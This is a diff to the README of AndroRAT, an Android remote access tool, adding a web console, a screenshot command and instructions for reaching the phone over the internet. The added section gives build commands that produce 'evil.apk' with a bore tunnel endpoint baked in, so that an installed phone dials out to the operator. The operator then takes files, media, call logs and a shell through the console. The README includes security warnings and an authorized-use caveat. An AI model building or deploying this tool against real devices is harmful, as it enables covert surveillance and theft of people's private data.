@@ -5,7 +5,7 @@
 [![Twitter Follow](https://img.shields.io/twitter/follow/karma9874?label=Follow&style=social)](https://twitter.com/karma9874)
 [![GitHub followers](https://img.shields.io/github/followers/karma9874?label=Follow&style=social)](https://github.com/karma9874)
 
-AndroRAT is a tool designed to give the control of the android system remotely and retrieve informations from it. Androrat is a client/server application developed in Java Android for the client side and the Server is in Python.
+AndroRAT is a tool designed to give the control of the android system remotely and retrieve informations from it. Androrat is a client/server application developed in Java Android for the client side and the Server is in Python. The server ships with a live **web console** (terminal feed, command runner, event logs, error tracker, media dump gallery).
 
 > ### ⚠ Security notice — read this first
 > The command channel is **plaintext and unauthenticated**: SMS, call logs,
@@ -152,9 +152,28 @@ Usage:
   Flags:
     -i, --ip                Listener IP address (0.0.0.0 to accept from anywhere)
     -p, --port              Listener port number
+    --web-port              Web console port (default 8787; 0 disables)
+    --web-host              Web console bind address (default 127.0.0.1)
+    --web-token             Require this token for the web console
 ```
 After running the `shell` mode you will get an interpreter of the device. When
 a session closes the listener keeps running — the device reconnects on its own.
+
+## Web console
+
+Every server run also starts a **web console** (default `http://127.0.0.1:8787`)
+— a live control & telemetry dashboard for the same session the CLI drives:
+
+* **Overview** — session state, device info, counters with sparklines, one-click command cards
+* **Terminal** — the live interpreter feed plus a command bar (CLI and console share one command bus, so either can drive the device)
+* **Logs** — every session event with level filters, search, export, clear
+* **Errors** — grouped issue tracker: message, count, first/last seen, source
+* **Dumps** — gallery of captured images, audio, video and text with previews and downloads
+
+The console binds to `127.0.0.1` by default. If you expose it (e.g. `--web-host 0.0.0.0`),
+**always** set `--web-token <secret>` — the token is passed as `?token=<secret>`
+or `Authorization: Bearer <secret>`. Live updates use Server-Sent Events; all
+log events are also persisted under `logs/session-*.log`.
 
 Commands which can run on the interpreter
 ```
@@ -175,6 +194,7 @@ Commands which can run on the interpreter
     clear                      --> clears the screen
     getClipData                --> return the current saved text from the clipboard
     getMACAddress              --> returns the mac address of the device
+    screenshot                 --> captures the screen (see note below)
     exit                       --> close the session (device will reconnect)
 ```
 In the sh shell there are some sub commands
@@ -182,7 +202,59 @@ In the sh shell there are some sub commands
     get [full_file_path]        --> downloads the file to the local machine (file size upto 16 MB)
     put [filename]              --> uploads the file to the android device (/sdcard/temp/)
 ```
-Dumps land in `Dumps/` (audio as `.m4a`, video as `.mp4`, pictures as `.jpg`).
+Dumps land in `Dumps/` (audio as `.m4a`, video as `.mp4`, pictures as `.jpg`,
+screenshots as `.png`).
+
+> **Screenshot note:** non-root screen capture uses Android's MediaProjection
+> API, which **always shows a system consent dialog on the device** (and a
+> capture indicator on Android 10+). Silent screen capture is not possible for
+> third-party apps on stock Android — if the prompt is declined or the device
+> runs Android < 5, the command returns an empty result and the console logs
+> the failure.
+
+## Using it over the internet (mobile data / any WiFi, not just your LAN)
+
+The architecture is always: **phone dials OUT → tunnel endpoint → your machine**.
+No inbound ports are needed on either side, so it works from mobile data, a
+friend's WiFi, or anywhere else.
+
+1. Install a tunnel provider (see above) — for a stable endpoint use **bore**
+   with a pinned port:
+   ```bash
+   cargo install bore-cli      # or grab a release binary from GitHub
+   ```
+2. Build the APK through the tunnel. This starts the tunnel, pins its public
+   port, **bakes the endpoint into the APK**, and starts the listener + web
+   console on your machine:
+   ```bash
+   python3 androRAT.py --build --tunnel bore --tunnel-port 41235 -o evil.apk
+   ```
+   Output ends with something like:
+   ```
+   [INFO] Tunnel [bore] endpoint: bore.pub:41235  ->  127.0.0.1:8000
+   [INFO] Web console at http://127.0.0.1:8787
+   ```
+3. Install `evil.apk` on the phone and open it once (grant the permission
+   prompts). The phone connects **outbound** to `bore.pub:41235` — over mobile
+   data or any WiFi — and the tunnel carries the session back to your listener.
+4. Operate from the CLI interpreter or the web console. The listener keeps
+   running after `exit`; the device reconnects on its own.
+5. Restart behavior: with `--tunnel-port` pinned, the **same APK keeps working**
+   after a reboot of your machine (as long as that port is still free on
+   bore.pub). Without pinning, every tunnel restart gets a random port and the
+   APK must be rebuilt.
+
+**Alternatives:** `--tunnel pinggy` needs zero install (stock ssh) but the free
+tier dies after 60 minutes and assigns a new port each run. Direct `-i <your
+public IP> -p <port>` works if your ISP gives you a real public IP with port
+forwarding.
+
+**Understand the exposure:** the device channel is **plaintext and
+unauthenticated** — the tunnel operator can read it, and anyone who finds the
+public endpoint can connect as a "device". Pick an unguessable pinned port
+(e.g. `--tunnel-port 41235` not 8080), keep the web console on 127.0.0.1 with
+`--web-token`, and use this only against devices you own and are authorized to
+test.
 
 ## Examples
 
@@ -197,7 +269,7 @@ Dumps land in `Dumps/` (audio as `.m4a`, video as `.mp4`, pictures as `.jpg`).
 
 ## Tests and CI
 
-* `python3 -m pytest tests/` — 24 tests covering the protocol session layer
+* `python3 -m pytest tests/` — 37 tests covering the protocol session layer, the web console and the logger
   (framing, split/merged messages, disconnects), the smali config patcher,
   input validation, and file-transfer parsing.
 * GitHub Actions runs the Python tests and builds the Android app
@@ -248,12 +320,11 @@ Generated build output (`Compiled_apk/build/`, `Android_Code/app/release/`,
 
 ## TODO
 * ~~Ngrok support~~ (replaced with bore/pinggy tunnels)
+* ~~Screenshot command~~ (MediaProjection, consent-gated)
 * Move the transport to HTTPS/Websocket (enables zrok/Cloudflare free tiers and encrypts the channel)
 * Authenticated sessions (pre-shared key handshake)
 * Raise targetSdk towards 33+ (needs a full background-execution rework)
-* Regenerate the `Compiled_apk` smali snapshot from the fixed sources
 * Set up multi client
-* Add screenshot command
 
 ## License
 AndroRAT is licensed under MIT license take a look at the [LICENSE](LICENSE) for more information.
